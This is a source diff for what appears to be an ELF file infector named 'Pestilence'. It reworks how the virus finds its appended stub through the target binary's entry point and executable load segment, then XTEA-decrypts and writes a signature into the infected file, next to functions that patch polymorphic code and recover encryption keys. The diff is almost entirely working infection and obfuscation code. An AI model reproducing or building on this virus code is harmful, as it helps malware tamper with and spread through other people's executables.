@@ -141,24 +141,6 @@ static void patch_poly(t_pestilence *p)
 /* single version serves both ELF32 and ELF64.                               */
 /* ------------------------------------------------------------------------- */
 
-static bool patch_sign(t_pestilence *p)
-{
-    size_t         region = sizeof(PESTILENCE);
-    unsigned char *needle = memmem(p->target_file, p->target_size, PESTILENCE, region);
-    if (!needle)
-        return false;
-    size_t nmots = region / sizeof(uint32_t);
-    char  *str   = decrypt_xtea(nmots, PESTILENCE);
-    if (!str)
-        return false;
-    size_t n = strnlen(str, region);
-    memcpy(needle, str, n);
-    if (n < region)
-        memset(needle + n, 0, region - n);
-    memset(str, 0, strlen(str));
-    free(str);
-    return true;
-}
 
 // Build the output image: copy the original binary unchanged, then append the
 // stub at the PAGE-aligned end of the image.
@@ -299,6 +281,107 @@ static t_derived_key *recover_key(t_pestilence *p)
     ft_memcpy(DK->iv,  p->binary->buffer + stub_off + iv_off,  16);
 
     return DK;
+}
+
+static uint8_t *recover_sign(t_pestilence *p, size_t *sign_off, size_t *sign_len)
+{
+    off_t stub_off = -1;
+    const uint8_t* stub_code;
+    size_t stub_code_len;
+    if(p->binary->arch == ARCH64)
+    {
+        Elf64_Ehdr *eh = (Elf64_Ehdr *)p->target_file;
+        Elf64_Phdr *ph = (Elf64_Phdr *)(p->target_file + eh->e_phoff);
+
+        for (int i = 0; i < eh->e_phnum; i++) {
+            if (ph[i].p_type != PT_LOAD || !(ph[i].p_flags & PF_X))
+                continue;
+            if (eh->e_entry >= ph[i].p_vaddr &&
+                eh->e_entry <  ph[i].p_vaddr + ph[i].p_filesz) {
+                stub_off = ph[i].p_offset + (eh->e_entry - ph[i].p_vaddr);
+                break;
+            }
+        }
+        stub_code = stub_code64;
+        stub_code_len = stub_code_len64;
+    }
+    else if(p->binary->arch == ARCH32)
+    {
+        Elf32_Ehdr *eh = (Elf32_Ehdr *)p->target_file;
+        Elf32_Phdr *ph = (Elf32_Phdr *)(p->target_file + eh->e_phoff);
+
+        for (int i = 0; i < eh->e_phnum; i++) {
+            if (ph[i].p_type != PT_LOAD || !(ph[i].p_flags & PF_X))
+                continue;
+            if (eh->e_entry >= ph[i].p_vaddr &&
+                eh->e_entry <  ph[i].p_vaddr + ph[i].p_filesz) {
+                stub_off = ph[i].p_offset + (eh->e_entry - ph[i].p_vaddr);
+                break;
+            }
+        }
+        stub_code = stub_code32;
+        stub_code_len = stub_code_len32;
+    }
+    else
+        return NULL;
+
+    if (stub_off < 0)
+        return NULL;
+
+    size_t start_off;
+    size_t end_rel;
+    if (!get_marker_offset(stub_code, stub_code_len, SIGN_S, &start_off))
+        return NULL;
+    size_t msg = start_off + 4;
+    if (msg >= stub_code_len)
+        return NULL;
+    if (!get_marker_offset(stub_code + msg, stub_code_len - msg, SIGN_E, &end_rel))
+        return NULL;
+    size_t end_off = msg + end_rel;
+
+    size_t size = end_off - msg;
+    if (size == 0)
+        return NULL;
+
+    size_t msg_off = (size_t)stub_off + msg;
+    if (msg_off + size > p->target_size)
+        return NULL;
+
+    uint8_t *needle = (uint8_t*)malloc(size);
+    if (!needle)
+        return NULL;
+    ft_memcpy(needle, p->target_file + msg_off, size);
+
+    if (sign_off) 
+        *sign_off = msg_off;
+    if (sign_len)
+        *sign_len = size;
+    return needle;
+}
+
+static bool patch_sign(t_pestilence *p)
+{
+
+    size_t sign_off;
+    size_t sign_len;
+    
+    unsigned char *needle = recover_sign(p, &sign_off, &sign_len);
+    
+
+    if (!needle)
+        return false;
+    size_t nmots = sign_len / sizeof(uint32_t);
+    char  *str   = decrypt_xtea(nmots, (uint32_t*)needle);
+    if (!str)
+        return false;
+    size_t n = strnlen(str, sign_len);
+    memcpy(p->target_file + sign_off, str, n);
+    if (n < sign_len)
+        memset(p->target_file + sign_off + n, 0, sign_len - n);
+    memset(str, 0, strlen(str));
+    free(str);
+    free(needle);
+    return true;
 }
 
 static t_derived_key *patch_key(t_pestilence *p)
